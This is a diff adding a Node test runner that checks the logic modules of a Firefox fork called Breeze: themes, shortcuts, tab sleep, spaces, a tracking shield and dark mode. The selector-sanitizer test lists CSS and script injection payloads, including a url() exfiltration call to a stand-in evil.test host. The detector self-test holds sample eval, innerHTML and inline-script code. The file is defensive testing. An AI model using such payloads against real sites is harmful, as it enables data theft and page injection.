@@ -1,0 +1,513 @@
+#!/usr/bin/env node
+/**
+ * Layer 1 — Pure Logic & XPCOM Unit Verification (2-8s)
+ *
+ * 1. Verifies BreezePrefs.sys.mjs logic directly in Node with mock Services.prefs.
+ * 2. Verifies BreezeThemes.sys.mjs (all 5 palettes light & dark, WCAG AA >= 4.5:1 contrast, FF 162 tokens).
+ * 3. Verifies BreezeShortcuts.sys.mjs (Phase 1+2+3 shortcuts, 0 conflicts, arrow keys, Ctrl+,, clean link stripping).
+ * 4. Verifies BreezeTabSleep.sys.mjs (sleepPace thresholds, keepAwakeHosts wildcards, media/PiP/WebRTC/pinned exemptions, tabLifeHours expiry).
+ * 5. Verifies BreezeSpaces.sys.mjs (CRUD, reordering, default protection, cycling, container allocation, sharesSignIns).
+ * 6. Verifies BreezeShield.sys.mjs (host normalization, paused hosts, ETP/GPC/HTTPS-Only config).
+ * 7. Verifies BreezeCurtainParent.sys.mjs (strict selector sanitizer rejecting XSS/CSS-injection/exfil vectors, store CRUD, CSS gen).
+ * 8. Verifies BreezeDuskParent.sys.mjs (per-site overrides, auto-Dusk look gating, docs.google.com skip, CSS modes).
+ * 9. Self-tests Layer 0 Anti-Zen & CSP detectors against synthetic violations (proves zero false negatives).
+ * 10. Validates branding & Phase 0–3 overlay/test manifest completeness.
+ * 11. Runs `./mach xpcshell-test browser/components/breeze/test/unit/` if engine/ objdir is built.
+ */
+
+import assert from 'node:assert/strict';
+import { spawnSync } from 'node:child_process';
+import fs from 'node:fs';
+import path from 'node:path';
+import { fileURLToPath } from 'node:url';
+import { PROJECT_ROOT, loadBreezePrefs, parsePrefsText } from './lib/breeze-prefs-parser.mjs';
+import {
+  auditCssText,
+  auditChromeJsText,
+  auditChromeHtmlText,
+  auditPrefsMap,
+} from './audit-anti-zen.mjs';
+import { auditRuntimePrefs } from '../overlay/browser/components/breeze/BreezePrefs.sys.mjs';
+import {
+  BREEZE_THEME_IDS,
+  resolveThemeTokens,
+  buildThemeCssProperties,
+} from '../overlay/browser/components/breeze/BreezeThemes.sys.mjs';
+import {
+  BREEZE_SHORTCUTS,
+  parseShortcutCombo,
+  formatShortcutCombo,
+  resolveEffectiveShortcuts,
+  detectShortcutConflicts,
+  matchesKeyEvent,
+  stripTrackingParams,
+} from '../overlay/browser/components/breeze/BreezeShortcuts.sys.mjs';
+import {
+  SLEEP_PACE_MINUTES,
+  normalizeHost,
+  parseKeepAwakeHosts,
+  isHostKeptAwake,
+  isTabEligibleForSleep,
+  isTabExpired,
+} from '../overlay/browser/components/breeze/BreezeTabSleep.sys.mjs';
+import {
+  DEFAULT_SPACE_ID,
+  SPACE_COLORS,
+  SPACE_ICONS,
+  normalizeSpacesList,
+  createSpaceRecord,
+  updateSpaceRecord,
+  deleteSpaceRecord,
+  moveSpaceRecord,
+  cycleSpaceId,
+  ensureSpaceContainer,
+} from '../overlay/browser/components/breeze/BreezeSpaces.sys.mjs';
+import {
+  normalizeShieldHost,
+  parsePausedHosts,
+  applyShieldGlobalConfig,
+  setHostShieldPaused,
+  getShieldStatusForUrl,
+} from '../overlay/browser/components/breeze/BreezeShield.sys.mjs';
+import {
+  isSafeCurtainSelector,
+  addVeilRule,
+  removeVeilRule,
+  clearHostVeils,
+  buildCurtainCssForHost,
+} from '../overlay/browser/components/breeze/BreezeCurtainParent.sys.mjs';
+import {
+  isDuskWantedForUrl,
+  setDuskSiteOverride,
+  buildDuskCss,
+} from '../overlay/browser/components/breeze/BreezeDuskParent.sys.mjs';
+
+function hexToRgb(hex) {
+  const clean = hex.replace('#', '');
+  const num = Number.parseInt(clean, 16);
+  return [(num >> 16) & 255, (num >> 8) & 255, num & 255];
+}
+
+function relativeLuminance([r, g, b]) {
+  const toLin = (c) => {
+    const s = c / 255;
+    return s <= 0.03928 ? s / 12.92 : ((s + 0.055) / 1.055) ** 2.4;
+  };
+  return 0.2126 * toLin(r) + 0.7152 * toLin(g) + 0.0722 * toLin(b);
+}
+
+function contrastRatio(hex1, hex2) {
+  const l1 = relativeLuminance(hexToRgb(hex1));
+  const l2 = relativeLuminance(hexToRgb(hex2));
+  const [hi, lo] = l1 >= l2 ? [l1, l2] : [l2, l1];
+  return (hi + 0.05) / (lo + 0.05);
+}
+
+function makeMockPrefsBranch(initial = {}) {
+  const store = new Map(Object.entries(initial));
+  return {
+    getBoolPref: (k, fb) => (store.has(k) ? Boolean(store.get(k)) : fb),
+    setBoolPref: (k, v) => store.set(k, Boolean(v)),
+    getIntPref: (k, fb) => (store.has(k) ? Number(store.get(k)) : fb),
+    setIntPref: (k, v) => store.set(k, Number(v)),
+    getStringPref: (k, fb) => (store.has(k) ? String(store.get(k)) : fb),
+    setStringPref: (k, v) => store.set(k, String(v)),
+    _store: store,
+  };
+}
+
+export async function runLayer1() {
+  const t0 = performance.now();
+  const checks = [];
+
+  async function runCheck(name, fn) {
+    const c0 = performance.now();
+    try {
+      const detail = await fn();
+      checks.push({ name, ok: true, durationMs: Math.round(performance.now() - c0), detail: detail ?? null });
+    } catch (err) {
+      checks.push({
+        name,
+        ok: false,
+        durationMs: Math.round(performance.now() - c0),
+        error: err instanceof Error ? err.message : String(err),
+      });
+    }
+  }
+
+  await runCheck('breeze-prefs.js parses cleanly and satisfies BreezePrefs.sys.mjs runtime audit', () => {
+    const map = loadBreezePrefs();
+    assert.ok(map.size >= 45, `Expected >= 45 Breeze prefs, found ${map.size}`);
+
+    const mockBranch = {
+      getBoolPref: (k, fb) => (map.has(k) ? Boolean(map.get(k).value) : fb),
+      getIntPref: (k, fb) => (map.has(k) ? Number(map.get(k).value) : fb),
+      getStringPref: (k, fb) => (map.has(k) ? String(map.get(k).value) : fb),
+    };
+    const violations = auditRuntimePrefs(mockBranch);
+    assert.deepEqual(violations, []);
+    return { prefCount: map.size };
+  });
+
+  await runCheck('BreezeThemes.sys.mjs: all 5 themes (light & dark) map Firefox tokens & pass WCAG AA >= 4.5:1', () => {
+    assert.equal(BREEZE_THEME_IDS.length, 5);
+    const ratios = {};
+    for (const id of BREEZE_THEME_IDS) {
+      ratios[id] = {};
+      for (const look of ['light', 'dark']) {
+        const resolved = resolveThemeTokens(id, look);
+        const props = buildThemeCssProperties(resolved);
+        assert.equal(props['--toolbar-bgcolor'], resolved.tokens.frame);
+        assert.equal(props['--sidebar-background-color'], resolved.tokens.sidebarBg);
+        assert.equal(props['--toolbar-field-background-color'], resolved.tokens.urlBg);
+
+        const groundContrast = Math.round(contrastRatio(resolved.tokens.ink, resolved.tokens.ground) * 100) / 100;
+        const sidebarContrast = Math.round(contrastRatio(resolved.tokens.ink, resolved.tokens.sidebarBg) * 100) / 100;
+        const frameContrast = Math.round(contrastRatio(resolved.tokens.ink, resolved.tokens.frame) * 100) / 100;
+        assert.ok(groundContrast >= 4.5, `${id}/${look} ground contrast ${groundContrast} < 4.5`);
+        assert.ok(sidebarContrast >= 4.5, `${id}/${look} sidebar contrast ${sidebarContrast} < 4.5`);
+        assert.ok(frameContrast >= 4.5, `${id}/${look} frame contrast ${frameContrast} < 4.5`);
+        ratios[id][look] = { groundContrast, sidebarContrast, frameContrast };
+      }
+    }
+    return ratios;
+  });
+
+  await runCheck('BreezeShortcuts.sys.mjs: Phase 1–3 shortcuts (21 commands), 0 conflicts, arrow keys, Ctrl+, & clean link stripping', () => {
+    assert.ok(BREEZE_SHORTCUTS.length >= 21);
+    assert.deepEqual(detectShortcutConflicts({}), []);
+
+    const parsed = parseShortcutCombo('Ctrl+Alt+S');
+    assert.deepEqual(parsed, { ctrl: true, alt: true, shift: false, meta: false, key: 's' });
+    assert.equal(formatShortcutCombo(parsed), 'Ctrl+Alt+S');
+    assert.equal(matchesKeyEvent({ ctrlKey: true, altKey: true, shiftKey: false, metaKey: false, key: 'S' }, parsed), true);
+    assert.equal(matchesKeyEvent({ ctrlKey: true, altKey: false, shiftKey: false, metaKey: false, key: 's' }, parsed), false);
+
+    const parsedRight = parseShortcutCombo('Ctrl+Alt+Right');
+    assert.equal(matchesKeyEvent({ ctrlKey: true, altKey: true, shiftKey: false, metaKey: false, key: 'ArrowRight' }, parsedRight), true);
+
+    const parsedSettings = parseShortcutCombo('Ctrl+,');
+    assert.equal(matchesKeyEvent({ ctrlKey: true, altKey: false, shiftKey: false, metaKey: false, key: ',' }, parsedSettings), true);
+
+    const unbound = resolveEffectiveShortcuts({ 'view.fold': null });
+    assert.equal(unbound.has('view.fold'), false);
+
+    const conflicts = detectShortcutConflicts({ 'view.fold': 'Ctrl+Alt+S' });
+    assert.equal(conflicts.length, 1);
+
+    assert.equal(
+      stripTrackingParams('https://example.com/watch?v=123&utm_source=twitter&fbclid=xyz&gclid=999'),
+      'https://example.com/watch?v=123'
+    );
+    return { commands: BREEZE_SHORTCUTS.length, defaultConflicts: 0 };
+  });
+
+  await runCheck('BreezeTabSleep.sys.mjs: sleepPace, keepAwakeHosts wildcards, media/PiP/WebRTC exemptions & tabLifeHours', () => {
+    assert.deepEqual(SLEEP_PACE_MINUTES, { never: 0, sooner: 10, normal: 30, later: 120 });
+    assert.equal(normalizeHost('https://www.GitHub.com:443/user/repo'), 'github.com');
+
+    const keepAwakeHosts = parseKeepAwakeHosts('meet.google.com, *.slack.com\nwww.linear.app');
+    assert.equal(isHostKeptAwake('https://meet.google.com/room', keepAwakeHosts), true);
+    assert.equal(isHostKeptAwake('https://team.slack.com/messages', keepAwakeHosts), true);
+    assert.equal(isHostKeptAwake('https://linear.app/issues', keepAwakeHosts), true);
+    assert.equal(isHostKeptAwake('https://news.ycombinator.com/', keepAwakeHosts), false);
+
+    const now = 1_750_000_000_000;
+    const base = {
+      selected: false,
+      splitVisible: false,
+      alreadyDiscarded: false,
+      audible: false,
+      pictureInPicture: false,
+      webrtcActive: false,
+      pinned: false,
+      inGroup: false,
+      url: 'https://example.com/docs',
+      lastActiveAt: now - 35 * 60_000,
+      keepAwakeHosts,
+    };
+
+    assert.equal(isTabEligibleForSleep(base, { pace: 'normal', keepAwakeHosts }, now).eligible, true);
+    assert.equal(isTabEligibleForSleep(base, { pace: 'later', keepAwakeHosts }, now).eligible, false);
+    assert.equal(isTabEligibleForSleep(base, { pace: 'never', keepAwakeHosts }, now).eligible, false);
+    assert.equal(isTabEligibleForSleep({ ...base, selected: true }, { pace: 'sooner' }, now).reason, 'active');
+    assert.equal(isTabEligibleForSleep({ ...base, splitVisible: true }, { pace: 'sooner' }, now).reason, 'split-visible');
+    assert.equal(isTabEligibleForSleep({ ...base, audible: true }, { pace: 'sooner' }, now).reason, 'audible');
+    assert.equal(isTabEligibleForSleep({ ...base, pictureInPicture: true }, { pace: 'sooner' }, now).reason, 'pip');
+    assert.equal(isTabEligibleForSleep({ ...base, webrtcActive: true }, { pace: 'sooner' }, now).reason, 'webrtc');
+    assert.equal(isTabEligibleForSleep({ ...base, pinned: true }, { pace: 'sooner' }, now).reason, 'pinned');
+    assert.equal(isTabEligibleForSleep({ ...base, url: 'about:preferences' }, { pace: 'sooner' }, now).reason, 'internal-url');
+    assert.equal(
+      isTabEligibleForSleep({ ...base, url: 'https://team.slack.com/x' }, { pace: 'sooner', keepAwakeHosts }, now).reason,
+      'keep-awake-host'
+    );
+
+    assert.equal(isTabExpired({ ...base, lastActiveAt: now - 5 * 3_600_000 }, 4, now), true);
+    assert.equal(isTabExpired({ ...base, pinned: true, lastActiveAt: now - 5 * 3_600_000 }, 4, now), false);
+    assert.equal(isTabExpired({ ...base, inGroup: true, lastActiveAt: now - 5 * 3_600_000 }, 4, now), false);
+    assert.equal(isTabExpired({ ...base, lastActiveAt: now - 5 * 3_600_000 }, 0, now), false);
+    return { pacesTested: 4, exemptionsVerified: 9 };
+  });
+
+  await runCheck('BreezeSpaces.sys.mjs: Space CRUD, reordering, cycling, container allocation & sharesSignIns', () => {
+    assert.equal(SPACE_COLORS.length, 6);
+    assert.equal(SPACE_ICONS.length, 10);
+
+    let list = normalizeSpacesList('');
+    assert.equal(list.length, 1);
+    assert.equal(list[0].id, DEFAULT_SPACE_ID);
+
+    const c1 = createSpaceRecord(list, { name: 'Work', colour: 1, icon: 'briefcase' });
+    list = c1.list;
+    const c2 = createSpaceRecord(list, { name: 'Shared Reading', colour: 2, icon: 'book', sharesSignIns: true });
+    list = c2.list;
+    assert.equal(list.length, 3);
+
+    const upd = updateSpaceRecord(list, c1.space.id, { name: 'Engineering', icon: 'code' });
+    list = upd.list;
+    assert.equal(upd.space.name, 'Engineering');
+    assert.equal(upd.space.icon, 'code');
+
+    const moved = moveSpaceRecord(list, c2.space.id, -1);
+    assert.equal(moved.moved, true);
+    assert.equal(moved.list[1].id, c2.space.id);
+    list = moved.list;
+
+    assert.equal(cycleSpaceId(list, DEFAULT_SPACE_ID, 1), c2.space.id);
+    assert.equal(cycleSpaceId(list, DEFAULT_SPACE_ID, -1), c1.space.id);
+
+    let nextCid = 10;
+    const createdContainers = [];
+    const mockCis = {
+      getPublicIdentityFromId: (id) => createdContainers.find((c) => c.userContextId === id) || null,
+      create: (name, icon, color) => {
+        const rec = { userContextId: nextCid++, name, icon, color };
+        createdContainers.push(rec);
+        return rec;
+      },
+    };
+    const workCid = ensureSpaceContainer(upd.space, mockCis);
+    const sharedCid = ensureSpaceContainer(c2.space, mockCis);
+    const defaultCid = ensureSpaceContainer(list[0], mockCis);
+    assert.equal(workCid, 10);
+    assert.equal(sharedCid, 0);
+    assert.equal(defaultCid, 0);
+
+    assert.equal(deleteSpaceRecord(list, DEFAULT_SPACE_ID).deleted, false);
+    assert.equal(deleteSpaceRecord(list, c1.space.id).deleted, true);
+    return { spacesVerified: 3, isolatedContainerId: workCid, sharedContainerId: sharedCid };
+  });
+
+  await runCheck('Phase 3 BreezeShield.sys.mjs: ETP Strict config, host normalization & per-site pause/resume', () => {
+    assert.equal(normalizeShieldHost('https://www.News.Example.org/item'), 'news.example.org');
+    assert.equal(normalizeShieldHost('about:preferences'), '');
+    assert.deepEqual(parsePausedHosts('www.a.com, b.com, a.com'), ['a.com', 'b.com']);
+
+    const prefs = makeMockPrefsBranch();
+    const cfg = applyShieldGlobalConfig({ enabled: true, stripClickIds: true, sendGpc: true, httpsOnly: true }, prefs);
+    assert.equal(cfg.enabled, true);
+    assert.equal(prefs.getStringPref('browser.contentblocking.category', ''), 'strict');
+
+    setHostShieldPaused('https://news.example.org/story', true, { prefsBranch: prefs });
+    const pausedStatus = getShieldStatusForUrl('https://news.example.org/other', prefs);
+    assert.equal(pausedStatus.paused, true);
+    assert.equal(pausedStatus.active, false);
+
+    setHostShieldPaused('news.example.org', false, { prefsBranch: prefs });
+    assert.equal(getShieldStatusForUrl('https://news.example.org/', prefs).active, true);
+    return { hostNormalization: 'ok', pauseResumeCycle: 'ok' };
+  });
+
+  await runCheck('Phase 3 BreezeCurtainParent.sys.mjs: selector sanitizer rejects ALL CSS/XSS/exfil injection vectors', () => {
+    assert.equal(isSafeCurtainSelector('#cookie-banner'), true);
+    assert.equal(isSafeCurtainSelector('div.promo-card > span:nth-of-type(2)'), true);
+    assert.equal(isSafeCurtainSelector('section[data-ad="top"]'), true);
+
+    const attackVectors = [
+      '',
+      '*',
+      'html',
+      'body',
+      ':root',
+      'head',
+      '#x { background: url(https://evil.test/exfil) }',
+      '@import url("https://evil.test/pwn.css")',
+      'div { width: expression(alert(1)) }',
+      'div</style><script>alert(1)</script>',
+      'div/*comment*/',
+      'div;\nbody { display:none }',
+      'div[data-x="unbalanced]',
+      'div:nth-of-type(2',
+      'a'.repeat(260),
+    ];
+    for (const vec of attackVectors) {
+      assert.equal(isSafeCurtainSelector(vec), false, `Attack selector MUST be rejected: ${vec.slice(0, 40)}`);
+    }
+
+    let store = {};
+    const badAdd = addVeilRule(store, 'https://example.org/', { selector: '#x { background: url(http://evil) }' });
+    assert.equal(badAdd.added, false);
+    assert.equal(badAdd.reason, 'unsafe-selector');
+
+    const goodAdd = addVeilRule(store, 'https://www.Example.org/post', { selector: '#cookie-banner', label: 'Cookie' });
+    assert.equal(goodAdd.added, true);
+    store = goodAdd.store;
+    assert.equal(buildCurtainCssForHost(store, 'https://example.org/'), '#cookie-banner { display: none !important; }');
+
+    const rm = removeVeilRule(store, 'example.org', '#cookie-banner');
+    assert.equal(rm.removed, true);
+    assert.equal(buildCurtainCssForHost(rm.store, 'example.org'), '');
+
+    const add2 = addVeilRule({}, 'example.org', { selector: '.ad-slot' });
+    const cleared = clearHostVeils(add2.store, 'example.org');
+    assert.equal(cleared.cleared, true);
+    assert.equal(buildCurtainCssForHost(cleared.store, 'example.org'), '');
+
+    return { attackVectorsBlocked: attackVectors.length };
+  });
+
+  await runCheck('Phase 3 BreezeDuskParent.sys.mjs: per-site override, auto-Dusk look gating & CSS generation', () => {
+    const baseCfg = { enabled: false, mode: 'colours', sites: {} };
+    assert.equal(isDuskWantedForUrl('https://example.org/', baseCfg, true), false);
+
+    const ov = setDuskSiteOverride(baseCfg.sites, 'https://www.Example.org/docs', true);
+    assert.equal(isDuskWantedForUrl('https://example.org/other', { ...baseCfg, sites: ov.sites }, true), true);
+    assert.equal(isDuskWantedForUrl('https://example.org/other', { ...baseCfg, sites: ov.sites }, false), true);
+
+    assert.equal(isDuskWantedForUrl('https://example.org/', { enabled: true, sites: {} }, true), true);
+    assert.equal(isDuskWantedForUrl('https://example.org/', { enabled: true, sites: {} }, false), false);
+    assert.equal(isDuskWantedForUrl('https://docs.google.com/document/d/1', { enabled: true, sites: {} }, true), false);
+    assert.equal(isDuskWantedForUrl('about:preferences', { enabled: true, sites: {} }, true), false);
+
+    assert.ok(buildDuskCss('colours').includes('invert(0.88)'));
+    assert.ok(buildDuskCss('filter').includes('invert(0.92)'));
+    return { modesVerified: 2 };
+  });
+
+  await runCheck('Anti-Zen CSS, JS & Chrome XHTML CSP detectors catch synthetic violations (zero false negatives)', () => {
+    const badCss = `
+      #sidebar-main { backdrop-filter: blur(20px); transition: width 200ms ease; }
+      .boost-icon { animation: spin 1s linear infinite; }
+      #tabbrowser-tabpanels { border-radius: 12px; }
+    `;
+    const cssRules = new Set(auditCssText(badCss, 'synthetic.css').map((i) => i.rule));
+    assert.ok(cssRules.has('anti-zen/no-backdrop-filter'));
+    assert.ok(cssRules.has('anti-zen/no-infinite-chrome-animation'));
+    assert.ok(cssRules.has('anti-zen/compositor-only-transitions'));
+    assert.ok(cssRules.has('anti-zen/no-viewport-clip-mask'));
+
+    const badJs = `
+      el.innerHTML = userInput;
+      eval("1+1");
+      setInterval(() => tick(), 500);
+      window.addEventListener("resize", () => {});
+    `;
+    const jsRules = new Set(auditChromeJsText(badJs, 'overlay/browser/components/breeze/Bad.sys.mjs').map((i) => i.rule));
+    assert.ok(jsRules.has('security/no-innerhtml'));
+    assert.ok(jsRules.has('security/no-eval'));
+    assert.ok(jsRules.has('anti-zen/no-hot-polling'));
+    assert.ok(jsRules.has('anti-zen/listener-lifecycle-signal'));
+
+    const badHtml = `<html><head></head><body><button onclick="alert(1)">X</button><script>alert(1)</script></body></html>`;
+    const htmlRules = new Set(auditChromeHtmlText(badHtml, 'synthetic.xhtml').map((i) => i.rule));
+    assert.ok(htmlRules.has('security/chrome-strict-csp'));
+    assert.ok(htmlRules.has('security/no-inline-script'));
+    assert.ok(htmlRules.has('security/no-inline-event-handler'));
+
+    const zenLikePrefs = parsePrefsText(`
+      pref("browser.cache.disk.enable", false);
+      pref("media.memory_cache_max_size", 524288);
+      pref("browser.ml.enable", true);
+    `);
+    const prefIssues = auditPrefsMap(zenLikePrefs, 'zen-bad.js');
+    assert.ok(prefIssues.some((i) => i.message.includes('browser.cache.disk.enable')));
+    assert.ok(prefIssues.some((i) => i.message.includes('media.memory_cache_max_size')));
+    assert.ok(prefIssues.some((i) => i.message.includes('browser.ml.enable')));
+
+    return { cssCaught: cssRules.size, jsCaught: jsRules.size, htmlCaught: htmlRules.size, prefsCaught: prefIssues.length };
+  });
+
+  await runCheck('Breeze Phase 0–3 overlay & native Gecko test manifests are complete', () => {
+    const requiredFiles = [
+      'surfer.json',
+      'configs/mozconfig.artifact',
+      'configs/mozconfig.release',
+      'overlay/browser/branding/breeze/configure.sh',
+      'overlay/browser/branding/breeze/moz.build',
+      'overlay/browser/branding/breeze/pref/firefox-branding.js',
+      'overlay/browser/branding/breeze/locales/en-US/brand.ftl',
+      'overlay/browser/branding/breeze/default48.png',
+      'overlay/browser/branding/breeze/default64.png',
+      'overlay/browser/branding/breeze/default128.png',
+      'overlay/browser/branding/breeze/content/icon.svg',
+      'overlay/browser/components/breeze/moz.build',
+      'overlay/browser/components/breeze/jar.mn',
+      'overlay/browser/components/breeze/BreezePrefs.sys.mjs',
+      'overlay/browser/components/breeze/BreezeThemes.sys.mjs',
+      'overlay/browser/components/breeze/BreezeLayout.sys.mjs',
+      'overlay/browser/components/breeze/BreezeShortcuts.sys.mjs',
+      'overlay/browser/components/breeze/BreezeSpaces.sys.mjs',
+      'overlay/browser/components/breeze/BreezeTabSleep.sys.mjs',
+      'overlay/browser/components/breeze/BreezeShield.sys.mjs',
+      'overlay/browser/components/breeze/BreezeCurtainParent.sys.mjs',
+      'overlay/browser/components/breeze/BreezeCurtainChild.sys.mjs',
+      'overlay/browser/components/breeze/BreezeDuskParent.sys.mjs',
+      'overlay/browser/components/breeze/BreezeDuskChild.sys.mjs',
+      'overlay/browser/components/breeze/BreezeInit.sys.mjs',
+      'overlay/browser/components/breeze/content/breeze-chrome.css',
+      'overlay/browser/components/breeze/content/breeze-content.css',
+      'overlay/browser/components/breeze/content/breeze-preferences.xhtml',
+      'overlay/browser/components/breeze/content/breeze-preferences.css',
+      'overlay/browser/components/breeze/content/breeze-preferences.js',
+      'overlay/browser/components/breeze/test/unit/xpcshell.toml',
+      'overlay/browser/components/breeze/test/unit/test_breeze_prefs_invariants.js',
+      'overlay/browser/components/breeze/test/unit/test_breeze_themes_and_shortcuts.js',
+      'overlay/browser/components/breeze/test/unit/test_breeze_phase2_sleep_and_spaces.js',
+      'overlay/browser/components/breeze/test/unit/test_breeze_phase3_shield_curtain_dusk.js',
+      'overlay/browser/components/breeze/test/browser/browser.toml',
+      'overlay/browser/components/breeze/test/browser/browser_breeze_phase0_smoke.js',
+      'overlay/browser/components/breeze/test/browser/browser_breeze_phase1_ui.js',
+      'overlay/browser/components/breeze/test/browser/browser_breeze_phase2_spaces_and_sleep.js',
+      'overlay/browser/components/breeze/test/browser/browser_breeze_phase3_tools_and_settings.js',
+    ];
+    for (const rel of requiredFiles) {
+      assert.ok(fs.existsSync(path.join(PROJECT_ROOT, rel)), `Missing required file: ${rel}`);
+    }
+    return { verifiedFiles: requiredFiles.length };
+  });
+
+  const engineMach = path.join(PROJECT_ROOT, 'engine', 'mach');
+  const artifactObj = path.join(PROJECT_ROOT, 'engine', 'obj-breeze-artifact');
+  if (fs.existsSync(engineMach) && fs.existsSync(artifactObj)) {
+    await runCheck('Native Gecko ./mach xpcshell-test browser/components/breeze/test/unit/', () => {
+      const res = spawnSync('./mach', ['xpcshell-test', '--sequential', 'browser/components/breeze/test/unit/'], {
+        cwd: path.join(PROJECT_ROOT, 'engine'),
+        encoding: 'utf8',
+      });
+      assert.equal(res.status, 0, `mach xpcshell-test failed:\n${res.stdout}\n${res.stderr}`);
+      return { executed: true };
+    });
+  } else {
+    checks.push({
+      name: 'Native Gecko ./mach xpcshell-test (deferred until engine/ built)',
+      ok: true,
+      skipped: true,
+      detail: 'Run `npm run gecko:fetch && npm run gecko:build` to enable in-tree mach xpcshell execution',
+    });
+  }
+
+  return {
+    layer: 1,
+    name: 'Pure Logic & XPCOM Unit Verification',
+    ok: checks.every((c) => c.ok),
+    durationMs: Math.round(performance.now() - t0),
+    checks,
+  };
+}
+
+const isCli = process.argv[1] && path.resolve(process.argv[1]) === fileURLToPath(import.meta.url);
+if (isCli) {
+  const report = await runLayer1();
+  console.log(JSON.stringify(report, null, 2));
+  process.exit(report.ok ? 0 : 1);
+}
